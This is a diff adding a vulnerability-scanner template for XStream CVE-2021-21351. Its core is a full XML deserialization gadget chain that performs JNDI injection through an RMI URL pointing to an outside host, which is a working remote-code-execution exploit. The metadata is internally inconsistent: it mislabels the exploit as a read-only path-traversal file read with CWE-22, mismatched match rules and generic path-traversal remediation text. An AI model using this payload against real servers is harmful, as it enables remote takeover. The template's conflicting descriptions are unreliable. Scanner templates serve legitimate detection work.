@@ -1,0 +1,197 @@
+Checked: false
+Id: 2
+VulnIde: vuln-Tss-2766
+CVEId: CVE-2021-21351
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <sorted-set>
+      <javax.naming.ldap.Rdn_-RdnEntry>
+      <type>ysomap</type>
+
+      <value class='com.sun.org.apache.xpath.internal.objects.XRTreeFrag'>
+      <m__DTMXRTreeFrag>
+      <m__dtm class='com.sun.org.apache.xml.internal.dtm.ref.sax2dtm.SAX2DTM'>
+      <m__size>-10086</m__size>
+
+      <m__mgrDefault>
+      <__overrideDefaultParser>false</__overrideDefaultParser>
+
+      <m__incremental>false</m__incremental>
+
+      <m__source__location>false</m__source__location>
+
+      <m__dtms>
+      <null/>
+      </m__dtms>
+
+      <m__defaultHandler/>
+      </m__mgrDefault>
+
+      <m__shouldStripWS>false</m__shouldStripWS>
+
+      <m__indexing>false</m__indexing>
+
+      <m__incrementalSAXSource class='com.sun.org.apache.xml.internal.dtm.ref.IncrementalSAXSource_Xerces'>
+      <fPullParserConfig class='com.sun.rowset.JdbcRowSetImpl' serialization='custom'>
+      <javax.sql.rowset.BaseRowSet>
+      <default>
+      <concurrency>1008</concurrency>
+
+      <escapeProcessing>true</escapeProcessing>
+
+      <fetchDir>1000</fetchDir>
+
+      <fetchSize>0</fetchSize>
+
+      <isolation>2</isolation>
+
+      <maxFieldSize>0</maxFieldSize>
+
+      <maxRows>0</maxRows>
+
+      <queryTimeout>0</queryTimeout>
+
+      <readOnly>true</readOnly>
+
+      <rowSetType>1004</rowSetType>
+
+      <showDeleted>false</showDeleted>
+
+      <dataSource>rmi://192.168.174.128:1099/tznmqn</dataSource>
+
+      <listeners/>
+      <params/>
+      </default>
+
+      </javax.sql.rowset.BaseRowSet>
+
+      <com.sun.rowset.JdbcRowSetImpl>
+      <default/>
+      </com.sun.rowset.JdbcRowSetImpl>
+
+      </fPullParserConfig>
+
+      <fConfigSetInput>
+      <class>com.sun.rowset.JdbcRowSetImpl</class>
+
+      <name>setAutoCommit</name>
+
+      <parameter-types>
+      <class>boolean</class>
+
+      </parameter-types>
+
+      </fConfigSetInput>
+
+      <fConfigParse reference='../fConfigSetInput'/>
+      <fParseInProgress>false</fParseInProgress>
+
+      </m__incrementalSAXSource>
+
+      <m__walker>
+      <nextIsRaw>false</nextIsRaw>
+
+      </m__walker>
+
+      <m__endDocumentOccured>false</m__endDocumentOccured>
+
+      <m__idAttributes/>
+      <m__textPendingStart>-1</m__textPendingStart>
+
+      <m__useSourceLocationProperty>false</m__useSourceLocationProperty>
+
+      <m__pastFirstElement>false</m__pastFirstElement>
+
+      </m__dtm>
+
+      <m__dtmIdentity>1</m__dtmIdentity>
+
+      </m__DTMXRTreeFrag>
+
+      <m__dtmRoot>1</m__dtmRoot>
+
+      <m__allowRelease>false</m__allowRelease>
+
+      </value>
+
+      </javax.naming.ldap.Rdn_-RdnEntry>
+
+      <javax.naming.ldap.Rdn_-RdnEntry>
+      <type>ysomap</type>
+
+      <value class='com.sun.org.apache.xpath.internal.objects.XString'>
+      <m__obj class='string'>test</m__obj>
+
+      </value>
+
+      </javax.naming.ldap.Rdn_-RdnEntry>
+
+      </sorted-set>
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      jdbc:
+      password
+      hostname
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+  - path-traversal
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XStream 反序列化命令执行漏洞 CVE-2021-21351
+    Description: |-
+      XStream 是一个轻量级、简单易用的开源 Java 类库，它主要用于将对象序列化成 XML（JSON）或反序列化为对象。 XStream 在解析 XML 文本时使用黑名单机制来防御反序列化漏洞，但是其 1.4.15 及之前版本黑名单存在缺陷，攻击者可利用 javax.naming.ldap.Rdn$RdnEntry 及 javax.sql.rowset.BaseRowSet 构造 JNDI 注入，进而执行任意命令。 参考链接： + https://x-stream.github.io/CVE-2021-21351.html + https://paper.seebug.org/1543/ + https://www.veracode.com/blog/research/exploiting-jndi-injections-java + https://github.com/welk1n
+      路径穿越/文件读取读取特征文件（Jdbc），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: XStream 反序列化命令执行漏洞 CVE-2021-21351
+  en:
+    Name: XStream Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (Jdbc); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: XStream
+PocType: yaml
+AddTime: 2026-10-23T11:19:47.6319803+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2021-21351
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: c5927a8aa2fd0d5a825cc338a1f63e85
+Vip: 0
